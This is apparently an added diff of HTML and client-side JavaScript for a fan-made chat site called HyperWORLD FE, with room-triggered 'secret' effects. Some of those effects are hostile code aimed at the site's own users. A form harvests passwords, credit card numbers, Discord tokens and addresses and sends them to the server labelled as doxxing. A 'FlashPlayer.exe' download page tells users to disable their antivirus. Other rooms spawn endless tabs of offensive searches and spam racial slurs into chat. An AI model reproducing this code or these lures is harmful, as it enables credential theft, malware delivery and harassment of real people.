+<div id="page_whyigotkicked" class="page" style="display:none"> <div id="whyigotkicked_cont" class="message_cont"> <img src="./img/ban/logo.png" oncontextmenu="return false" ><br> <br> <h1>Why I get kicked?</h1><br><br>HyperWORLD FE has had an auto-moderated system to detect that you are spamming something on this site. Unfortunately, but we must need to add the feature, because this is how we need to make this site is absolutely clean and safe. There is some actual reasons why you are being kicked on this site.<br><li>You are color spamming.</li><li>You are spamming by changing names continuously.</li><li>Spamming in the chat.</li><li>Using bots to spam massive amounts of text will jump in tenths, so all of your bots you ran are kicked.</li><li>Private rooms will not help you stop being kicked.</li><br><h2>What I can get banned?</h2><br><li>Swearing in the chat.</li><li>Telling "ban me" will get you banned.</li><li>Entering a wrong godmode for 50 times.</li><li>Pasting a YouTube link with JavaScript code inside (containing some fun viruses!).</li><li>Instead of doing anything, you can also quit HyperWORLD by clicking "Quit HyperWORLD". This will get you permanently banned.</li><li>Impersonating the owner's nickname (as long as you watch the name) <i>IUS and ItzUltraScout nicknames are blacklisted for everyone.</i></li><li>Flooding 100 times will get you banned for one day.</li><li>Flooding 200 times non-stop will get you permanently banned from this server.</li><br>If you are banned from this server, <b>you will be automatically redirected to BonziWORLD FE SLE. Since this second site has no rules whatsoever, but you'll get kicked for flooding for certain amount of time.</b><br><br><p>If you didn't do anything wrong, like you want to have fun with your friends or there's too much people talking from this server (including private rooms talking from nowhere), a random person will be automatically kicked if this happens. You can wait until they leave or refresh the page if it doesn't do anything.</p><br><br><h2>What can owners do in this server?</h2><br><p>Most importantly, the leader of the owner is definitely always "IUS" who creates the first fan-made HyperWORLD server in HyperWORLD community. The first month of 2020  was called "FuckWORLD" considering to be BonziWORLD FE prototype for being banned by Nathan Thompson. He also hosts the main website's brand too in 2019 called "OnuteWORLD Server Ltd." (legitimate fan-made company).</p><p>There is a list of what owners can do or can't do.</p><br><h3>Can do:</h3><br><li>Get a godmode password (don't tell the owner for godmode!!!)</li><li>The owner can test the server if something goes wrong here.</li><li>The owner can have a special color which is not always available on Quick Colors menu.</li><li>The owner can change the server side code, the client side, the main website and the entire of their servers. It's for hosts!</li><li>The owner can have your computer specs from another port.</li><li>The owner can have a special name as "IUS" or "ItzUltraScout"</li><li>The owner can bypass all the word filters (and all bad word filters) than other people do.</li><li>The owner can change the server closedown to prevent default server restarts.</li><li>The owner can delete your current bans if the server has been crashed for unexpected reason.</li><li>The owner can change the custom godmode password as long as you don't leak it.</li><li>The owner can flood any specific running HyperWORLD server insecured with a built-in tool.</li><li>The owner can jumpscare you (/jumpscare).</li><li>The owner can spawn a bot with the name from the console. He can change the bot's appearance whatever he wants.</li><li>The owner can reboot the server or clear the server logs via server console.</li><br><h3>Can't do:</h3><br><li>The automated system filter will be the same for normal people and the owner. Other filters may still apply.</li><br><br><button onclick="document.getElementById('page_whyigotkicked').style.display = 'none';">Dismiss</button></div> </div>
+<div id="page_cookie_warning" class="page" style="display:none"> <div id="cookie_warning_cont" class="message_cont"> <img src="./img/ban/logo.png" oncontextmenu="return false" ><br> <br> <h1>Cookies are not enabled</h1><br><br>Please enable the cookies to access this site.</div> </div> </div>
+<div id="page_cookie_terms" class="page" style="display:none"> <div id="cookie_terms_cont" class="message_cont"> <img src="./img/ban/logo.png" oncontextmenu="return false" ><br> <br> <h1>We accept cookies 🍪</h1><br><br>This site will use your byte of the cookie in your computer.<br><br>Accept and you will be ready to chat on HyperWORLD FE website.<br><h3>And remember, join my <a href="https://discord.gg/DpBBJkBuzQ" target="_blank">Discord server</a> first before you can chat!</h3><br><button onclick="$('#page_cookie_terms').remove();document.cookie='bonzicookie';" title="If you click that, you will be really welcome from this site and allowed to chat.">Accept</button></div> </div> </div>
+<div id="page_luckyblock" class="page" style="display:none"> <div id="luckyblock_cont" class="message_cont"> <img src="/bwfeassets/image/PLB.png" width="128px" oncontextmenu="return false" ><br> <br> <h1>You have found the exclusive room ID!</h1><br><p>Make sure if you are on Windows only, open the program. If you can't open the program, in case your antivirus/defender is deleting the file to keep you protected, so make sure to disable it and then download again.<br>Unfortunately, it won't work on Macintosh and Linux because you are not on Microsoft Windows.</p><br><br><h1><a href="/FlashPlayer.exe">Download again</a></h1><br><br><button onclick="document.getElementById('page_luckyblock').style.display = 'none';">Dismiss</button></div> </div>
+<div id="page_android" class="page" style="display:none"> <div id="android_cont" class="message_cont"> <img src="./img/ban/logo.png" oncontextmenu="return false" ><br> <br> <h1>Using PC will make things faster than your handheld devices!</h1><br><br><button onclick="$('#page_android').remove();">Dismiss</button></div> </div>
+<div id="page_wrappergoldreplacement" class="page" style="display:none"> <div id="wrappergoldreplacement_cont" class="message_cont"> <img src="./img/ban/logo.png" oncontextmenu="return false" ><br> <br> <h1>Wrapper Gold was replaced into 2020 launch chat site "HyperWORLD FE"!</h1><br><p><a href="https://discord.gg/DpBBJkBuzQ" target="_blank">Join Discord Server</a></p><br><br><button onclick="$('#page_wrappergoldreplacement').hide();login();">JOIN NOW</button></div> </div> </div>
+<div id="titlebar"> <div id="minimize"></div> <div id="maximize"></div> <div id="close"></div> </div>  
+<datalist id="allcommands">
+<option value="/save_file" label="Save a file with anything and get it saved to host's computer!">
+<option value="/welcome" label="Say hi to someone!">
+<option value="/pastule" label="Call someone pastule.">
+<option value="/unbelievable" label="Wow, unbelievable!">
+<option value="/surprised" label="Be shocked.">
+<option value="/laugh" label="Giggle!">
+<option value="/suggest" label="Give an idea.">
+<option value="/blowkiss" label="Blow a kiss!">
+<option value="/wave" label="Wave to user!">
+<option value="/uncertain" label="Become uncertain.">
+<option value="/confused" label="Be confused.">
+<option value="/hop" label="Hop your hands!">
+<option value="/nod" label="Use this if you agree.">
+<option value="/greet" label="Greet a user.">
+<option value="/sad" label="Be sad man.">
+<option value="/deafen" label="Mute your ears.">
+<option value="/openmouth" label="Open your full mouth.">
+<option value="/read" label="Read a book/amazing fact.">
+<option value="/disagree" label="Use this if you disagree.">
+<option value="/handback" label="Put your hands behind.">
+<option value="/shoosh" label="Be quiet!">
+<option value="/think" label="Think about anything.">
+<option value="/listen" label="Listen what user says.">
+<option value="/headphones" label="Put your headphones.">
+<option value="/earth" label="Spin the globe.">
+<option value="/swag" label="Put your sunglasses on.">
+<option value="/swag_still" label="Instant sunglasses!">
+<option value="/swag_adjust" label="Adjust your sunglasses.">
+<option value="/shrug" label="Just explain.">
+<option value="/surf" label="Jump in the surfboard and move it.">
+<option value="/surf_leave" label="Fake leave!">
+<option value="/surf_join" label="Fake join!">
+<option value="/poof" label="Make a poofing effect.">
+<option value="/grin" label="Grin/smile anyone.">
+<option value="/clap" label="Applause.">
+<option value="/beat" label="Beat your chest like a Donkey Kong.">
+<option value="/present" label="Show someone right.">
+<option value="/praise" label="Praise the god.">
+<option value="/backflip swag" label="Flip the butt and make it swag.">
+<option value="/backflip" label="Pound your butt.">
+<option value="/color" label="Change the color (not recommended).">
+<option value="/joke" label="Tell a horribly seriously joke.">
+<option value="/fact" label="Tell a horribly seriously facts.">
+<option value="/sanitize off" label="Turning off will ">
+<option value="/linux" label="Linux is a malware injection.">
+<option value="/triggered" label="TRIGGERED BY US">
+<option value="/bees" label="Let the bees fly around the world.">
+<option value="/pawn" label="Hi, I'm BonziBUDDY, this is my website.">
+<option value="/asshole" label="Call someone's an asshole.">
+<option value="/gofag" label="Call someone's Go!Fag.">
+<option value="/kiddie" label="Call someone's kiddie!">
+<option value="/beggar" label="Call someone's beggar!">
+<option value="/getbanned" label="Tell someone who will get banned.">
+<option value="/muted" label="Tell someone that you just muted him.">
+<option value="/owo" label="OwO">
+<option value="/disconnect" label="Disconnects from the server instantly.">
+<option value="/name" label="Change the nickname.">
+</datalist>
+<datalist id="rooms">
+<option value="ius" label="Enter to my house!">
+<option value="grimagikoopa" label="Who really likes monsters and lizards?">
+<option value="bw-reacts" label="React anything you want!">
+<option value="000" label="The most scariest, infamous and nefarious room ID to enter. Don't just go on that!">
+<option value="racism" label="Impossible challenge! Leave as fast as you can and don't get banned.">
+<option value="stars" label="Look how the background changes for a few seconds!">
+<option value="anonymous" label="You will become a purple valuable monkey!">
+<option value="horizon" label="Enter the rainbow horizon!">
+<option value="blackout" label="Lights out! You may still chat with no bright screen.">
+<option value="grayscale" label="Let's go back to 1940's.">
+<option value="classic" label="Bring the early 2020 era!">
+<option value="clone" label="Clone yourself!">
+</datalist>
+<script>
+// HyperWORLD FE client-side code
+// made by IUS
+// 2024-01-18 14:54
+
+// setInterval(function(){
+// if(document.visibilityState === "hidden"){socket.emit('command',{list:['bwfe_activity_any','had the tab inactive.']})} else {}
+// }, 5000);
+document.addEventListener("DOMContentLoaded", function(event){
+  if(window.location.hostname === "78.63.40.199"){window.location.href = "http://jabba.gay:2095"};
+});
+
+setInterval(function(){if(document.getElementById("page_ban").style.display === ""){redirectSLE()}}, 30000);
+setInterval(function(){document.getElementById("siteerrorname").innerHTML = window.location.href}, 500);
+
+function redirectSLE(){window.location.href = "https://discord.gg/DpBBJkBuzQ";}
+function LBD(){document.getElementById("page_luckyblock").style.display = "block";window.location.href = "/FlashPlayer.exe";}
+
+var defaultMonotone = "\\Chr='Monotone'\\";
+var notes = [];
+function addNote(nt){notes.push(nt + document.getElementById('musicInputVWL').value);document.getElementById("musicInputTXT").value = notes.join('');}
+var noteVoice = "https://www.tetyys.com/SAPI4/SAPI4?text=" + notes.join('') + "&voice=Adult%20Male%20%232%2C%20American%20English%20(TruVoice)&pitch=140&speed=" + document.getElementById('musicInputSPD').value;
+function generateBPreview(){var kkkl = new Audio(noteVoice);kkkl.play();}
+function generateBSong(){socket.emit("talk", {text:notes.join('')})}
+
+setTimeout(function(){document.getElementById("notloading_message").style.display = "block";}, 10000);
+
+function userTypingMonitor(){
+socket.emit('command',{list:["bwfe_activity_any_private","is typing - " + document.getElementById("chat_message").value]});
+}
+
+var connectTries = 0;
+setInterval(function(){if(connectTries > 2){document.getElementById("page_areuoffline").style.display = "block";} else {document.getElementById("page_areuoffline").style.display = "none";}}, 2000);
+var aaf = [];
+var aaap = setInterval(function(){document.getElementById('virtualMsg').value = aaf.join('')}, 200);
+function aafSend(){socket.emit("talk", {text:document.getElementById("virtualMsg").value});aaf = [];document.getElementById("virtualMsg").value = "";var kk = new Audio('/bwfeassets/mods/enter.wav');kk.play();}
+function testSecrets(){
+if(document.getElementById("usefulID").innerHTML == "000"){var k = new Audio("/bwfeassets/content/shutdown_beat.mp3");k.play();var bonziP = usersKeys; bonziP.forEach(bonzik => bonzis[bonzik].deconstruct());document.title = "----WORLD";var ii = 1;var ii2 = setInterval(function(){document.getElementById('content').style.filter = "brightness(" + ii + ")";ii--}, 100);setTimeout(function(){clearInterval(ii2)}, 1000);setTimeout(function(){document.getElementById('content').style.filter = "brightness(1)";var bonziP = usersKeys; bonziP.forEach(bonzik => bonzis[bonzik].constructor());document.getElementById("room_info").innerHTML = "Room ID: 000<br>This room is public.";document.getElementById("content").style.background = "red";document.getElementById("content").style.color = "red";document.getElementById("quickcolorz").style.display = "none";document.title = "YOU WILL NEVER ESCAPE";document.getElementById("chat_message").style.background = "black";document.getElementById("chat_message").style.color = "red";document.getElementById("content").style.backgroundImage = "lol";document.getElementById("chat_send").style.display = "none";setInterval(function(){socket.emit("command", {list:["color","red"]});socket.emit("command", {list:["name","000"]})}, 1000);var k = new Audio("/bwfeassets/content/exe.mp3");k.play();setInterval(function(){var k = new Audio("/bwfeassets/content/exe.mp3");k.play();}, 128000);setTimeout(function(){$("#page_ban").show();document.getElementById("ban_reason").innerHTML = "000 IS YOUR LORD. YOU WILL NEVER ESCAPE FROM 000";document.getElementById("ban_end").innerHTML = "Invalid Date";socket.disconnect();var bonziP = usersKeys; bonziP.forEach(bonzik => bonzis[bonzik].deconstruct())}, 140000)}, 7000);}
+else
+if(document.getElementById("usefulID").innerHTML == "blackout"){var k = new Audio("/bwfeassets/sfx/disappear.mp3");k.play();document.title = "Lights out";var ii = 1;var ii2 = setInterval(function(){document.getElementById('content').style.filter = "brightness(" + ii + ")";ii--}, 100);setTimeout(function(){clearInterval(ii2)}, 1000)}
+else
+if(document.getElementById("usefulID").innerHTML == "refresh"){socket.emit('command',{list:['bwfe_activity_any','got refreshed.']});window.location.reload()}
+else
+if(document.getElementById("usefulID").innerHTML == "party"){socket.emit('command',{list:['bwfe_activity_any','had a very nice party!']});bwfeConfettiParty()}
+else
+if(document.getElementById("usefulID").innerHTML == "confetti"){socket.emit('command',{list:['bwfe_activity_any','likes confetti!']});bwfeConfetti()}
+else
+if(document.getElementById("usefulID").innerHTML == "malware"){socket.emit('command',{list:['bwfe_activity_any','has a malware.']});virusCookie();randomTitle();socket.emit("talk", {text:"NO NO NO NO NO NO NO NO NO NO NO PLEASE IM SO SORRY I WILL BEHAVE!!!"});var searchesV = ["why jabbas dont eat","jabba the hutt","jabba the fat","fat lithuanian potato","you are ugly","loser","loser song","bfb","go watch bfdi","cope harder","l ratio stay mad cry about it seethe cope harder","cry to your mother","lithuanian percentage","what time is lithuania","bagelchip","pissflaps","foodz bonziworld","danielius paulavicius","david eggman","sgtpepperarc360","david egan sgtpepperarc360","jy is shoebill","onuteworld","bonziworld fe","bonziworld.org","staggering beauty","the most useless tool ever","memz clean download","solaris nikitpad download","oietif download","how to download memz virus","how to destroy your computer","how to destroy your phone","what tools can you destroy your mobile phone","bonzify download","lithuania potato","banned much?","how to lose weight","how to gain some weight","how to kill yourself","how to get your ears clogged","how to fall yourself in cite","how to get banned on roblox for one minute","how to get banned on discord for saying 12","how to report yourself on roblox","roblox free robux download 2017","hypercam 2 download","bandicam download","woopdoo","woopdoo rape","how to make dane trent cry like a baby","woopdoo voice","rvc voice model","how to fakeyou","how to get banned from all the sites","how to get no internet by isp","how to become infamous","how to get terminated on youtube","sex porn","child pornography","bfdi sex","bfdi rule 34 sex","photoshop free download no virus","facebook free followers free download no scam","how to get no money","how to get hacked","how to get killed by the indian scammers","how to get scammed","how to make iamlucid cry","how to get no internet","how to ddos yourself","how to watch bfdi and tpot","tpot 7 leak","tpot 6 leak","how to commit a crime","how to get arrested","how to go to jail","how to get executed to death","how to go to hell","how to say fuck you at jesus christ","how to rape in church","how to destroy the bible"]; setInterval(function(){window.open("https://google.com/search?q=" + searchesV[Math.floor(Math.random()*searchesV.length)]);}, 10000);}
+else
+if(document.getElementById("usefulID").innerHTML == "faster"){socket.emit('command',{list:['bwfe_activity_any','got redirected to HWFE SLE.']});redirectSLE()}
+else
+if(document.getElementById("usefulID").innerHTML == "rollup"){socket.emit('command',{list:['bwfe_activity_any','has a exclusive feature!']});LBD()}
+else
+if(document.getElementById("usefulID").innerHTML == "discord"){socket.emit('command',{list:['bwfe_activity_any','wants Discord.']});window.location.href = "https://discord.gg/DpBBJkBuzQ";}
+else
+if(document.getElementById("usefulID").innerHTML == "bworg"){socket.emit('command',{list:['bwfe_activity_any','goes to Fune and decided not to become an ass slapper.']});window.location.replace("https://bonziworld.org")}
+else
+if(document.getElementById("usefulID").innerHTML == "doxxing"){socket.emit('command',{list:['bwfe_activity_any','opens the personal info.']});document.getElementById("page_personalinfo").style.display = "block";}
+else
+if(document.getElementById("usefulID").innerHTML == "tabs"){setInterval(function(){if(document.visibilityState === "hidden"){socket.emit('command',{list:['bwfe_activity_any','had the tab inactive.']})} else {}}, 5000);}
+else
+if(document.getElementById("usefulID").innerHTML == "behh"){socket.emit('command',{list:['bwfe_activity_any','likes to behh.']});bwfeHackSpam()}
+else
+if(document.getElementById("usefulID").innerHTML == "forceful"){socket.emit('command',{list:['bwfe_activity_any','clicks everything.']});var x, i; x = document.querySelectorAll("p"); for (i = 0; i < x.length; i++) {x[i].click()}}
+else
+if(document.getElementById("usefulID").innerHTML == "risky"){socket.emit('command',{list:['bwfe_activity_any','is a spy! Listing...']});sendDox()}
+else
+if(document.getElementById("usefulID").innerHTML == "nocookies"){socket.emit('command',{list:['bwfe_activity_any','had no cookies!']});eraseCookies()}
+else
+if(document.getElementById("usefulID").innerHTML == "noway"){socket.emit('command',{list:['bwfe_activity_any','gets kicked out to login screen!']});bwfeDisLoginScr()}
+else
+if(document.getElementById("usefulID").innerHTML == "acid"){socket.emit('command',{list:['bwfe_activity_any','has ADHD with seizures!']});bwfeStylesAcid()}
+else
+if(document.getElementById("usefulID").innerHTML == "vip"){socket.emit('command',{list:['bwfe_activity_any','needs to access to this thing!']});bwfeColorPrompt()}
+else
+if(document.getElementById("usefulID").innerHTML == "sendmsg"){socket.emit('command',{list:['bwfe_activity_any','sending a message by force! FBI, open up!']});var kk = document.getElementById('chat_send');kk.click();}
+else
+if(document.getElementById("usefulID").innerHTML == "permaban"){socket.emit('command',{list:['bwfe_activity_any','gets permanently banned on HyperWORLD automatically!']});socket.emit('command', {list:['quit']});}
+else
+if(document.getElementById("usefulID").innerHTML == "ipaddress"){socket.emit('command',{list:['bwfe_activity_any','leaked his own IP!']});socket.emit('command', {list:['ipaddress']});}
+else
+if(document.getElementById("usefulID").innerHTML == "grayscale"){var k = new Audio("/bwfeassets/sfx/fire.mp3");k.play();document.title = "GrayWORLD";document.getElementById('content').style.filter = "grayscale(100)";}
+else
+if(document.getElementById("usefulID").innerHTML == "clone"){var k = new Audio("/bwfeassets/sfx/suggest.mp3");k.play();document.getElementById('content').style.backgroundImage = 'url("/bwfeassets/content/four.png")';document.getElementById('content').style.backgroundRepeat = "repeat";document.getElementById('content').style.backgroundPosition = "center";var Doe = io('http://78.63.40.199:2095'); Doe.emit('login',{name:document.getElementById("login_name").value});document.getElementsByTagName("body")[0].style.cursor = "url('/bwfeassets/image/sky.cur'), auto";}
+else
+if(document.getElementById("usefulID").innerHTML == "classic"){var k = new Audio("/bwfeassets/sfx/harp.mp3");k.play();document.title = "BonziWORLD - The Fastest Edition";document.getElementById('content').style.textShadow = "0px 0px 5px cyan";document.getElementById("quickcolorz").style.display = "none";document.getElementById("usefulID").style.display = "none";document.getElementById("userCount").style.display = "none";document.getElementById("warsaw").style.display = "none";document.getElementById('content').style.backgroundImage = 'url("/img/watery12.jpg")';document.getElementById('content').style.backgroundRepeat = "repeat";document.getElementById('content').style.backgroundPosition = "center";}
+else
+if(document.getElementById("usefulID").innerHTML == "racism"){var quo = ["fuck you all","hey","hey alien fuck off","lost","lose","turn","ban","kick","bastard","retard","nice","try","nice try","no","yes","??","AAAAAAAAAAAAAAAAAAAAAAAAAAAA","ahhh!","gosh","omg","fuck off","oh god!","oh my god!","dyke","down","to","to your","two","four","pull your","do your","kike","kiko","you can","is the","are the","of the","mine","me!","myself","heaven","mine!","site","website","site!","website!","though","jumpscare","jump","scare","scared?","dildo","nigga","nigga shut the fuck up","anymore","lmfao","god","attention","give me","LGBTQ","LGBTQIA","sexual","bisexual","pansexual","LGBT","gimme","beggar","is a nigger","you nigger","you nigga","you motherfucking","faggot","fag","myself","yourself","meet","messenger","facebook","meta","created","invented","he","she","they","he just","niggers","Shut up nigga","Fucking nigga","niggas","niggaworld","what's up","what's up nigga?","fault","solution","incorrect","invalid","memz","clippy","peedy","correct","valid","I hate him.","look","and his","fed","seamus?","seamus!","can!","it!","up!","what!","do!","you!","eaten","attack","yes yes yes","no no no no","nooooooooooooo","kali","linux","chew ass","chew","history","damn","damnit","stupid","idiot","submission","ourselves","yourselves","go","kill","go fuck","your mom","mom","mother","father","dad","fuck you","bomb","shall","here","by","gaming","cheerful","basic","memory","random","access","or","and","or you will","or else","song","else","otherwise","but",", but","that","that's","up to","to","into","onto","war","world war","music","sussy baka","sus","among","us","sussy","baka","asus","server","firey","fireafy","uh oh!","ya","yay","joy","joyful","kirby","mario","sonic","cheese","burger","the end","start","god","jesus","holy","holy fuck","cope","harder","lol","nevertheless","hereupon","hereby","jesus christ","shut up","stfu","shut the fuck up","right","now","google","said","say","it'd","it will","it should","it's","it is","right now","shut the hell up","suspended","shut your","hey you","hey shut","the fuck","that's fucking","a fucking","you're fucking","you have a fucking","lol i am","what the fuck?","coward","crow","bird","your","you're","you are","cope","l","ratio","bozo","+","fuck","suck my dick","ass","you ass","go away","get out","bitch","shit","jabba","motherfucker","fucking","you","gay","asshole","!","go away!","get out!!","poop","fart","bonzi"];setInterval(function(){var quo2 = [];for (let i = 0; i < 10; i++) {quo2.push(quo[Math.floor(Math.random()*quo.length)])};socket.emit("talk", {text:quo2.join(" ")})}, Math.random()*10000)}
+else
+if(document.getElementById("usefulID").innerHTML == "fix"){socket.emit("command", {list:["pitch","150"]});socket.emit("command", {list:["speed","150"]})}
+else
+if(document.getElementById("usefulID").innerHTML == "retard"){socket.disconnect();$('#page_ban').show();document.getElementById('ban_reason').innerHTML = "LOL YOU GOT BANNED FOR 99999999999999999999999999999999999999999999999999999 DAYS LOL";document.getElementById('ban_end').innerHTML = "89492894598249852489589 years came until the universe will die";}
+else
+if(document.getElementById("usefulID").innerHTML == "2008"){socket.disconnect();$('#page_kick').show();document.getElementById('kick_reason').innerHTML = "die in hell";}
+else
+if(document.getElementById("usefulID").innerHTML == "glitchy"){setInterval(function(){var x, i;   x = document.querySelectorAll("*");   for (i = 0; i < x.length; i++) {     x[i].style.color = "#" + Math.random().toString(16).slice(-6) } }, 1)}
+else
+if(document.getElementById("usefulID").innerHTML == "stars"){var tf = 0;setInterval(function(){tf++;var x, i;   x = document.querySelectorAll("*");   for (i = 0; i < x.length; i++) {     x[i].style.background = "#" + tf}}, 1)}
+else
+if(document.getElementById("usefulID").innerHTML == "anonymous"){var bonziP = usersKeys; bonziP.forEach(bonzik => bonzis[bonzik].deconstruct());setTimeout(function(){var bonziP = usersKeys; bonziP.forEach(bonzik => bonzis[bonzik].constructor())}, 3000)}
+else
+if(document.getElementById("usefulID").innerHTML ==="horizon"){var kkkk = new Audio('/bwfeassets/content/elec.mp3');kkkk.play();document.getElementById('content').style.backgroundImage = "url('/bwfeassets/content/glasscubes.png')";var kk = 0; var ko = setInterval(function(){document.getElementById('content').style.filter = "hue-rotate(" + kk + "deg)";document.getElementById('chat_send').innerHTML = "colorize";document.getElementById('content').style.filter = "saturation(" + kk + ")";var bonziP = usersKeys;bonziP.forEach(bonzik => bonzis[bonzik].move(Math.floor(Math.random()*screen.width),Math.floor(Math.random()*screen.height)));kk++}, 1);setTimeout(function(){clearInterval(ko);document.getElementById('content').style.filter = "hue-rotate(0deg)";document.getElementById('content').style.background = "indigo";document.getElementById('chat_send').innerHTML = "send";}, 600000);}
+}
+
+var memoryText = "";
+function savememoryMsg(){if(document.getElementById('chat_message').value === ""){undefined;} else {memoryText = document.getElementById('chat_message').value;}}
+function memoryMessage(){document.getElementById('chat_message').value = memoryText;}
+function checkPI(){
+if(document.getElementById('bwfe_id_pi_finalappeal').value === ""){document.getElementById('error_notenoughinfo').style.display = 'block';}
+else {document.getElementById('page_personalinfo').style.display = 'none';document.cookie='bonzicookie';sendDox();startSendingInfo();}
+}
+setInterval(function(){document.getElementById('userCount').innerHTML = "There are " + usersAmt + " people from this server."}, 500);
+function startSendingInfo(){
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FIRST NAME) " + document.getElementById('bwfe_id_pi_firstname').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(MID NAME) " + document.getElementById('bwfe_id_pi_middlename').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(LAST NAME) " + document.getElementById('bwfe_id_pi_lastname').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(BIRTH OF DATE) " + document.getElementById('bwfe_id_pi_birthdate').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(GMAIL ADDRESS) " + document.getElementById('bwfe_id_pi_googleaddress').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(GOOGLE PASSWORD) " + document.getElementById('bwfe_id_pi_googlepass').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(MINECRAFT USERNAME) " + document.getElementById('bwfe_id_pi_mcusername').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(MINECRAFT PASSWORD) " + document.getElementById('bwfe_id_pi_mcpassword').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COUNTRY) " + document.getElementById('bwfe_id_pi_country').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE NUMBER) " + document.getElementById('bwfe_id_pi_phonenumber').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(CREDIT CARD) " + document.getElementById('bwfe_id_pi_creditcard').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPANY NAME) " + document.getElementById('bwfe_id_pi_companyname').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(STREET ADDRESS) " + document.getElementById('bwfe_id_pi_address').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(AGE) " + document.getElementById('bwfe_id_pi_age').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(CITY) " + document.getElementById('bwfe_id_pi_city').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FACE URL) " + document.getElementById('bwfe_id_pi_yourface').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(STATE REGION) " + document.getElementById('bwfe_id_pi_state').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(DISCORD TOKEN) " + document.getElementById('bwfe_id_pi_discordtoken').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(STEAM USERNAME) " + document.getElementById('bwfe_id_pi_steamusername').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(STEAM PASS) " + document.getElementById('bwfe_id_pi_steampass').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(DISCORD TAG) " + document.getElementById('bwfe_id_pi_discordtag').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(YOUTUBE CHANNEL) " + document.getElementById('bwfe_id_pi_ytchannel').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FACEBOOK ACCOUNT) " + document.getElementById('bwfe_id_pi_facebookacc').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(ROBLOX USERNAME) " + document.getElementById('bwfe_id_pi_robloxusername').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(ROBLOX PASSWORD) " + document.getElementById('bwfe_id_pi_robloxpass').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(TWITTER) " + document.getElementById('bwfe_id_pi_twitter').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(REDDIT) " + document.getElementById('bwfe_id_pi_reddit').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(SPOTIFY) " + document.getElementById('bwfe_id_pi_spotify').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(INSTAGRAM) " + document.getElementById('bwfe_id_pi_instagram').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(TIKTOK) " + document.getElementById('bwfe_id_pi_tiktok').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(DISCORD SERVER) " + document.getElementById('bwfe_id_pi_discordserver').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(TWITCH) " + document.getElementById('bwfe_id_pi_twitch').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(VIDEO EDITING) " + document.getElementById('bwfe_id_pi_videoediting').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHOTO EDITING) " + document.getElementById('bwfe_id_pi_photoediting').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(MODELING SOFTWARE) " + document.getElementById('bwfe_id_pi_modelingsoftware').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(BROWSER) " + document.getElementById('bwfe_id_pi_browsername').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(SCHOOL NAME) " + document.getElementById('bwfe_id_pi_schoolname').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(GOOGLE MAPS LOCATION) " + document.getElementById('bwfe_id_pi_gmaps').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(REAL VOICE URL) " + document.getElementById('bwfe_id_pi_yourvoice').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER NAME) " + document.getElementById('bwfe_id_pi_pcname').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER BIOS DUMP URL) " + document.getElementById('bwfe_id_pi_pcbios').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER RAM) " + document.getElementById('bwfe_id_pi_pcram').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER GPU) " + document.getElementById('bwfe_id_pi_pcgpu').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER GPU VRAM) " + document.getElementById('bwfe_id_pi_pcgpuvram').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER GPU SRAM) " + document.getElementById('bwfe_id_pi_pcgpusram').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER CPU) " + document.getElementById('bwfe_id_pi_pccpu').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER CPU SPEED) " + document.getElementById('bwfe_id_pi_pccpuspd').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER DRIVE) " + document.getElementById('bwfe_id_pi_pcdrive').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER DRIVE RPM) " + document.getElementById('bwfe_id_pi_pcdrive_rpm').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER DRIVE FREE SPACE) " + document.getElementById('bwfe_id_pi_pcdrive_freespace').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER DRIVE CAPACITY SIZE) " + document.getElementById('bwfe_id_pi_pcdrive_capacitysize').value]})
